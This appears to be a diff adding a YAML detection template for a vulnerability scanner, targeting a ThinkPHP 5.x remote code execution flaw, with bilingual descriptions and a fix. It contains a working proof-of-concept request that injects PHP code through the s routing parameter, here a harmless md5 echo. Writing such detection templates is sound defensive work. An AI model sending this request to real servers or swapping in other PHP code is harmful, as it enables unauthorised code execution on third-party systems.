@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-tp-view-driver-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php?s=index/\think\view\driver\Php/display&content=%3C?php%20var_dump(md5(2333));?%3E'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 调用 \think\view\driver\Php 的 display 方法渲染任意 PHP 代码片段
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: f7e0b956540676a129760a3eae309294
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: ThinkPHP
+Lang:
+  - php
+Tags:
+  - rce
+  - thinkphp
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP view driver Php display 任意代码执行（MD5 回显）
+    Description: |
+      ThinkPHP 5.x 多版本存在模板引擎类加载缺陷：通过 s 参数路由到 \think\view\driver\Php
+      并调用 display/content 方法时，攻击者可让框架直接渲染任意 PHP 代码。
+      判定依据（**强特征回显**）：注入 content=<?php var_dump(md5(2333));?>，漏洞实例响应体
+      中会出现 md5(2333)=f7e0b956540676a129760a3eae309294（var_dump 输出）。
+      已知边界：仅在目标框架路由未被 WAF 拦截时可达；未命中不判定漏洞（漏报而非误报）。
+      本模板只执行无害的 md5 求值，不落任何文件。
+    Solution: |
+      升级 ThinkPHP 至官方修复版本；WAF/路由层拦截 \think\ 命名空间调用。
+  en:
+    Name: ThinkPHP view driver Php display Arbitrary Code Execution (MD5 Echo)
+    Description: |
+      Multiple ThinkPHP 5.x versions allow routing the s parameter to the
+      \think\view\driver\Php class; calling display/content renders arbitrary PHP code.
+      Detection (strong evidence): content=<?php var_dump(md5(2333));?> makes a vulnerable
+      instance echo md5(2333)=f7e0b956540676a129760a3eae309294.
+      Known limits: unreachable when a WAF blocks namespace routing; a miss is a false
+      negative, not a false positive. This template only evaluates md5 and writes no file.
+    Solution: |
+      Upgrade ThinkPHP to the patched version; block \think\ namespace calls at WAF/router level.
